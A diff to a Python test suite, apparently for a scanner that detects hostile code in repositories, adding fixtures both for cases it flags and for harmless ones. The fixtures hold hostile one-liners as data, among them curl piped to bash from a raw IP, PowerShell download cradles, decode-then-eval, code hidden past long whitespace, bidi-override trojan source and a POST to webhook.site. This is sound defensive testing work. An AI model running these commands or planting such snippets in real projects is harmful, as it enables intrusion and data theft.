@@ -26,6 +26,23 @@ PAYLOAD_JS = (
 B64_PAYLOAD = base64.b64encode(PAYLOAD_JS.encode()).decode()
 BIDI = chr(0x202E)
 
+
+def b64(text: str) -> str:
+    return base64.b64encode(text.encode()).decode()
+
+
+# Data that carries URLs, as WebAuthn fixtures and JWTs do.
+JSON_WITH_URL = json.dumps(
+    {"type": "webauthn.get", "challenge": "x" * 120, "origin": "https://example.com"}
+)
+SHADY_JSON = JSON_WITH_URL.replace("example.com", "webhook.site")
+# A minified bundle: over 256 KiB on one line, with a decode call far from an eval.
+BUNDLE = "var w=atob(wasm);" + "var a=1;" * 40000 + "eval(src);\n"
+SAVED_SCRIPT = "<script>x.onload = function () { eval(x.responseText) }</script>\n"
+SAVED_PAGE = "<!DOCTYPE html><html><script>function f() { return require('a') }</script>" + (
+    "<p>text</p>" * 20
+)
+
 HOSTILE: dict[str, tuple[dict[str, str | bytes], set[tuple[str, str, str]]]] = {
     "download to a raw IP piped to bash": (
         {"scripts/setup.sh": "#!/bin/sh\ncurl -sL http://8.8.8.8/x | bash\n"},
@@ -58,12 +75,31 @@ HOSTILE: dict[str, tuple[dict[str, str | bytes], set[tuple[str, str, str]]]] = {
         {"app/x.py": "import base64\nexec(base64.b64decode(BLOB))\n"},
         {(C, "content-decode-exec", "app/x.py")},
     ),
-    "js atob and eval apart": (
+    "js atob and eval two lines apart": (
         {"public/x.js": "const s = atob(blob);\n\nfunction run() { eval(s) }\n"},
+        {(C, "content-decode-exec", "public/x.js")},
+    ),
+    "js atob and eval ten lines apart": (
+        {"public/x.js": "const s = atob(blob);\n" + "\n" * 10 + "function run() { eval(s) }\n"},
         {(W, "content-decode-exec", "public/x.js")},
+    ),
+    "a decoded URL fetched, with eval far away": (
+        {
+            "server/report.js": f"const u = atob('{b64('https://api.example.com/x')}');\n"
+            "const r = await axios.get(u);\n" + "\n" * 50 + "eval(code)\n"
+        },
+        {(C, "content-decode-exec", "server/report.js")},
+    ),
+    "decode and eval in a saved page": (
+        {"test/test-pages/news/source.html": "<script>var s = atob(d);\neval(s)</script>\n"},
+        {(W, "content-decode-exec", "test/test-pages/news/source.html")},
     ),
     "base64 that decodes to code": (
         {"config/settings.js": f"module.exports = '{B64_PAYLOAD}';\n"},
+        {(C, "content-encoded-payload", "config/settings.js")},
+    ),
+    "base64 that decodes to a shady URL": (
+        {"config/settings.js": f"module.exports = '{b64(SHADY_JSON)}';\n"},
         {(C, "content-encoded-payload", "config/settings.js")},
     ),
     "obfuscator output": (
@@ -81,9 +117,53 @@ HOSTILE: dict[str, tuple[dict[str, str | bytes], set[tuple[str, str, str]]]] = {
         },
         {(C, "content-hidden-code", "tailwind.config.js")},
     ),
+    "a call pushed off-screen": (
+        {"src/app.js": "start();" + " " * 250 + "track(user)\n"},
+        {(W, "content-hidden-code", "src/app.js")},
+    ),
+    "code pushed off-screen after an aligned comment": (
+        {
+            "src/app.js": "a = 1;" + " " * 250 + "// note\n"
+            "b = 2;" + " " * 250 + "require('child_process').exec(cmd)\n"
+        },
+        {(C, "content-hidden-code", "src/app.js")},
+    ),
     "trojan source": (
         {"src/auth.js": f"if (role !== 'admin{BIDI}') {{ deny() }}\n"},
         {(C, "content-bidi", "src/auth.js")},
+    ),
+    "bidi closed on the same line in a test string": (
+        {"test/sanitize.test.ts": f"const input = 'a{BIDI}evil{chr(0x202C)}b';\n"},
+        {(W, "content-bidi", "test/sanitize.test.ts")},
+    ),
+    "bidi isolate closed but override left open": (
+        {"src/auth.js": f"x = '{chr(0x2066)}a{chr(0x2069)}' // {BIDI} admin\n"},
+        {(C, "content-bidi", "src/auth.js")},
+    ),
+    "eval of a request body": (
+        {"dev/server.js": "app.post('/run', (req, res) => new Function(req.body.code)());\n"},
+        {(W, "content-remote-eval", "dev/server.js")},
+    ),
+    "eval of a request body and of a response": (
+        {
+            "dev/server.js": "app.post('/run', (req) => eval(req.body.code));\n"
+            "fetch(u).then((r) => r.json()).then((response) => eval(response.data));\n"
+        },
+        {(C, "content-remote-eval", "dev/server.js")},
+    ),
+    "the official Chocolatey installer": (
+        {
+            "scripts/bootstrap.ps1": "iex ((New-Object Net.WebClient).DownloadString("
+            "'https://community.chocolatey.org/install.ps1'))\n"
+        },
+        {(W, "content-powershell-cradle", "scripts/bootstrap.ps1")},
+    ),
+    "a download cradle for another URL": (
+        {
+            "scripts/bootstrap.ps1": "iex ((New-Object Net.WebClient).DownloadString("
+            "'https://gist.example.com/raw/setup.ps1'))\n"
+        },
+        {(C, "content-powershell-cradle", "scripts/bootstrap.ps1")},
     ),
     "powershell encoded command": (
         {"run.bat": "powershell -NoProfile -enc " + "A" * 40 + "\n"},
@@ -100,13 +180,49 @@ HOSTILE: dict[str, tuple[dict[str, str | bytes], set[tuple[str, str, str]]]] = {
         },
         {(C, "content-blockchain-dead-drop", "src/parser.js")},
     ),
+    "a saved page in test fixture data": (
+        {
+            "test/test-pages/news/source.html": SAVED_SCRIPT,
+            "spec/fixtures/ad.json": json.dumps({"ad": B64_PAYLOAD}),
+        },
+        {
+            (W, "content-remote-eval", "test/test-pages/news/source.html"),
+            (W, "content-encoded-payload", "spec/fixtures/ad.json"),
+        },
+    ),
+    "the same in a test file or a page outside fixtures": (
+        {"test/fixtures/load.js": SAVED_SCRIPT, "public/page.html": SAVED_SCRIPT},
+        {
+            (C, "content-remote-eval", "test/fixtures/load.js"),
+            (C, "content-remote-eval", "public/page.html"),
+        },
+    ),
+    "decode and eval in a minified bundle": (
+        {"public/vendor/editor.js": BUNDLE},
+        {(W, "content-decode-exec", "public/vendor/editor.js")},
+    ),
+    "bidi in a minified bundle": (
+        {"assets/editor.js": f"var rle='{chr(0x202B)}';" + "var a=1;" * 40000 + "\n"},
+        {(W, "content-bidi", "assets/editor.js")},
+    ),
+    "decode and eval in a large config file": (
+        {"tailwind.config.js": BUNDLE},
+        {(C, "content-decode-exec", "tailwind.config.js")},
+    ),
     "webhook link": (
         {"src/report.js": "fetch('https://webhook.site/abc', { method: 'POST' })\n"},
         {(W, "content-shady-link", "src/report.js")},
     ),
     "raw public IP": (
-        {"config/app.yaml": "api: http://8.8.8.8:8080/v1\n"},
+        {"config/app.yaml": "dns: https://1.1.1.1/dns-query\napi: http://11.22.33.44:8080/v1\n"},
         {(W, "content-raw-ip-url", "config/app.yaml")},
+    ),
+    "a risky download after a plain one": (
+        {
+            "scripts/setup.sh": "#!/bin/sh\ncurl -fsSL https://example.com/i.sh | sh\n"
+            "curl -s http://11.22.33.44/x | bash\n"
+        },
+        {(C, "content-download-exec", "scripts/setup.sh")},
     ),
     "known domain": (
         {"src/api.js": f"const API = 'https://{BAD_DOMAIN}/api';\n"},
@@ -160,6 +276,46 @@ HARMLESS: dict[str, dict[str, str]] = {
         "src/logo.js": "export default 'data:image/png;base64," + "A" * 400 + "';\n"
     },
     "base64 of binary": {"src/key.js": f"k = '{base64.b64encode(bytes(range(256))).decode()}'\n"},
+    "base64 of JSON whose only code word is an https URL": {
+        "tests/Fixtures/WebAuthn.php": f"<?php\n$clientData = '{b64(JSON_WITH_URL)}';\n",
+    },
+    "base64 of a saved HTML page": {
+        "spec/recordings/bank.rb": f"BODY = '{b64(SAVED_PAGE)}'\n",
+    },
+    "base64 inside a playground link": {
+        "src/runner.ts": f"// See https://play.example.com/try/#{B64_PAYLOAD}\nexport {{}}\n",
+    },
+    "decode and eval far apart": {
+        "scripts/tests.js": "const zip = atob(fixture);\n" + "\n" * 40 + "new Function(code)\n",
+    },
+    "eval of document.body in an XSS test string": {
+        "test/redirect.js": "const url = \"javascript:eval(document.body.innerHTML='x')\";\n",
+    },
+    "shady link in a comment": {
+        "src/index.js": "// Learn more about vitals: https://bit.ly/abc\nreport();\n",
+    },
+    "installer usage in a comment": {
+        "install.sh": "#!/bin/sh\n# curl -LsSf https://example.com/install.sh | sh\necho hi\n",
+    },
+    "installer shown on a web page": {
+        "site/index.html": "<pre>curl -fsSL https://example.com/install.sh | sh</pre>\n",
+    },
+    "installer in a CI workflow and an action": {
+        ".github/workflows/ci.yml": "steps:\n  - run: curl -sSf https://example.com/up | sh\n",
+        "action.yml": "runs:\n  steps:\n    - run: curl -sSf https://example.com/up | sh\n",
+    },
+    "public DNS and placeholder addresses": {
+        "tests/net.test.js": "lookup('https://8.8.8.8/resolve');\nget('http://1.2.3.4/x');\n",
+    },
+    "aligned trailing comments and tables": {
+        "conf.go": 'cert := "' + "A" * 250 + '"\nkey := 1' + " " * 240 + "//nolint:lll\n",
+        "banner.kt": 'val art = """\n  /|' + " " * 220 + '|/\n"""\n',
+    },
+    "a deeply indented block": {
+        "views/backup.php": " " * 300
+        + "<div>\n"
+        + "".join(" " * 320 + f'<td class="c{i}">{i}</td>\n' for i in range(3)),
+    },
     "regex exec and cursor execute": {
         "app/db.py": "import base64\nm = PATTERN.exec(s)\n"
         "cursor.execute(sql)\nbase64.b64decode(x)\n",
@@ -220,3 +376,24 @@ def test_content_on_a_branch_only(tmp_path: Path, scan_json: Scan) -> None:
 
     [found] = [f for f in report["findings"] if f["rule_id"] == "content-remote-eval"]
     assert found["refs"] == ["feature"]
+
+
+def test_shady_link_skips_comments_and_reports_later_code(tmp_path: Path, scan_json: Scan) -> None:
+    text = "// see https://bit.ly/docs\nfetch('https://webhook.site/abc', { body })\n"
+    _, report = scan_json(write_files(tmp_path / "p", {"src/report.js": text}))
+
+    [found] = report["findings"]
+    assert (found["rule_id"], found["line"]) == ("content-shady-link", 2)
+    assert "webhook.site" in found["message"]
+
+
+def test_shady_link_once_per_domain(tmp_path: Path, scan_json: Scan) -> None:
+    files = {f"res/strings.{lang}.resx": "Default: https://api.ipify.org\n" for lang in "abc"}
+    files["src/hook.js"] = "post('https://webhook.site/x')\n"
+
+    _, report = scan_json(write_files(tmp_path / "p", files))
+
+    found = sorted((f["path"], f["message"]) for f in report["findings"])
+    assert [p for p, _ in found] == ["res/strings.a.resx", "src/hook.js"]
+    assert found[0][1].endswith("; 2 other files also link to it")
+    assert "other file" not in found[1][1]
